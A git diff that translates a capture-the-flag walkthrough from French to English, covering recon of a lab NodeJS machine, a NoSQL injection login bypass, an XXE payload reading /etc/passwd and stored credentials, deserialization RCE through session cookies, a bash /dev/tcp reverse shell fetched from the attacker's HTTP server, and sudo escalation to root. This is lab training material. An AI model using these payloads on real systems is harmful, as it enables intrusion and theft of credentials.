@@ -35,15 +35,15 @@ layout:
 
 ## Reconnaissance
 
-**Vérification de la Connectivité VPN**
+**VPN Connectivity Check**
 
-Vérification de la connexion VPN pour assurer une communication stable avec la machine cible.
+Checking the VPN connection to ensure stable communication with the target machine.
 
 <figure><img src="../../../.gitbook/assets/image (2881).png" alt=""><figcaption></figcaption></figure>
 
-**Recherche des ports ouverts avec Nmap :**
+**Searching for open ports with Nmap:**
 
-Exploration des ports ouverts et exportation dans le fichier "allPorts" dans le répertoire Nmap:
+Exploring open ports and exporting to the "allPorts" file in the Nmap directory:
 
 ```bash
 nmap -p- --open -sS -n -Pn --min-rate 5000 -vvv 10.10.11.139
@@ -51,9 +51,9 @@ nmap -p- --open -sS -n -Pn --min-rate 5000 -vvv 10.10.11.139
 
 <figure><img src="../../../.gitbook/assets/image (2882).png" alt=""><figcaption></figcaption></figure>
 
-Scan de la version des ports avec Nmap 22,5000
+Port version scan with Nmap 22.5000
 
-Utilisation de Nmap pour scanner la version des ports et extraction des informations dans le fichier "targeted" :
+Using Nmap to scan the port version and extract the information into the "targeted" file:
 
 ```bash
 nmap -sCV -p22,5000 10.10.11.139 -oN targeted
@@ -61,18 +61,18 @@ nmap -sCV -p22,5000 10.10.11.139 -oN targeted
 
 <figure><img src="../../../.gitbook/assets/image (2883).png" alt=""><figcaption></figcaption></figure>
 
-### Analyse du Port 5000 - Application NodeJS
+### Port 5000 Analysis - NodeJS Application
 
 <figure><img src="../../../.gitbook/assets/image (2884).png" alt=""><figcaption></figcaption></figure>
 
-* Un panneau d'administration est découvert.
+* An administration panel is discovered.
 * L'utilisateur "admin" est valide.
 
 <figure><img src="../../../.gitbook/assets/image (2885).png" alt=""><figcaption></figcaption></figure>
 
 ## Vulnerability NoSQL Injection (Bypass d'authentification)
 
-Interception de la requête avec Burp Suite.
+Intercepting the request with Burp Suite.
 
 <figure><img src="../../../.gitbook/assets/image (2886).png" alt=""><figcaption></figcaption></figure>
 
@@ -93,15 +93,15 @@ Conversion en JSON et modification du `Content-Type` en `application/json` :
 }
 ```
 
-Résultat : Authentification réussie !
+Result: Authentication successful!
 
 <figure><img src="../../../.gitbook/assets/image (2887).png" alt=""><figcaption></figcaption></figure>
 
-## Exploitation de la vulnérabilité XXE Injection
+## Exploitation of the XXE Injection vulnerability
 
 <figure><img src="../../../.gitbook/assets/image (2888).png" alt=""><figcaption></figcaption></figure>
 
-Upload d'un fichier TXT : refusé, seuls les fichiers XML sont acceptés.
+Upload of a TXT file: refused, only XML files are accepted.
 
 ```
 Hello this is a test
@@ -123,7 +123,7 @@ Format requis :
 
 <figure><img src="../../../.gitbook/assets/image (2892).png" alt=""><figcaption></figcaption></figure>
 
-Envoi d'un fichier XML contenant une entité externe pour lire `/etc/passwd` :
+Sending an XML file containing an external entity to read `/etc/passwd`:
 
 ```xml
 <?xml version="1.0" encoding="UTF-8"?>
@@ -137,15 +137,15 @@ Envoi d'un fichier XML contenant une entité externe pour lire `/etc/passwd` :
 </post>
 ```
 
-Résultat : Le contenu de `/etc/passwd` est affiché.
+Result: The contents of `/etc/passwd` are displayed.
 
 <figure><img src="../../../.gitbook/assets/image (2893).png" alt=""><figcaption></figcaption></figure>
 
-* Découverte d'un utilisateur `admin`.
+* Discovery of a user `admin`.
 
 <figure><img src="../../../.gitbook/assets/image (2894).png" alt=""><figcaption></figcaption></figure>
 
-Injection pour lire `/opt/blog/server.js` et identifier les identifiants stockés.
+Injection to read `/opt/blog/server.js` and identify stored credentials.
 
 <figure><img src="../../../.gitbook/assets/image (2895).png" alt=""><figcaption></figcaption></figure>
 
@@ -163,13 +163,13 @@ Injection pour lire `/opt/blog/server.js` et identifier les identifiants stocké
 
 <figure><img src="../../../.gitbook/assets/image (2896).png" alt=""><figcaption></figcaption></figure>
 
-## Exploitation de la désérialisation NodeJS
+## Leveraging NodeJS deserialization
 
-* Découverte d'une fonction qui désérialise les cookies de session.
+* Discovered a function that deserializes session cookies.
 
 <div data-full-width="true"><figure><img src="../../../.gitbook/assets/image (2897).png" alt=""><figcaption></figcaption></figure></div>
 
-Création d'un Payload:
+Creating a Payload:
 
 {% code overflow="wrap" %}
 ```javascript
@@ -177,7 +177,7 @@ Création d'un Payload:
 ```
 {% endcode %}
 
-Écoute du trafic ICMP avec :
+Listening to ICMP traffic with:
 
 ```bash
 tcpdump -i tun0 icmp -n
@@ -193,7 +193,7 @@ tcpdump -i tun0 icmp -n
 ```
 {% endcode %}
 
-Construction d'une RCE via URL Encoding et injection dans les cookies.
+Construction of an RCE via URL Encoding and injection into cookies.
 
 <figure><img src="../../../.gitbook/assets/image (2899).png" alt=""><figcaption></figcaption></figure>
 
@@ -205,20 +205,20 @@ tcpdump -i tun0 icmp -n
 
 ### RCE - Vulnerability Deserialization (nodejs)
 
-Création d'un script de reverse shell `index.html` :
+Creating a `index.html` reverse shell script:
 
 ```bash
 #!/bin/bash 
 bash -i >& /dev/tcp/10.10.14.61/443 0>&1
 ```
 
-Démarrage d'un serveur HTTP :
+Starting an HTTP server:
 
 ```bash
 python3 -m http.server 80
 ```
 
-Mise en écoute :
+Listening:
 
 ```bash
 nc -nlvp 443
@@ -240,7 +240,7 @@ nc -nlvp 443
 ```
 {% endcode %}
 
-Résultat : Accès shell obtenu.
+Result: Shell access obtained.
 
 <figure><img src="../../../.gitbook/assets/{CB6EA705-F2D9-4542-971F-3B1D69444078}.png" alt=""><figcaption></figcaption></figure>
 
@@ -254,7 +254,7 @@ Résultat : Accès shell obtenu.
 
 <figure><img src="../../../.gitbook/assets/image (2901).png" alt=""><figcaption></figcaption></figure>
 
-Connexion à la base de données MongoDB (port 27017 ouvert) :
+Connection to MongoDB database (port 27017 open):
 
 ```bash
 mongo
@@ -273,13 +273,13 @@ db.users.find()
 
 ### Sudo (ALL:ALL)
 
-Vérification des privilèges sudo :
+Checking sudo privileges:
 
 ```bash
 sudo -l
 ```
 
-Résultat : l'utilisateur admin peut exécuter `sudo su` sans mot de passe.
+Result: the admin user can run `sudo su` without a password.
 
 <figure><img src="../../../.gitbook/assets/{2821239A-231F-4C9C-AA64-355C2E6C41C6}.png" alt=""><figcaption></figcaption></figure>
 
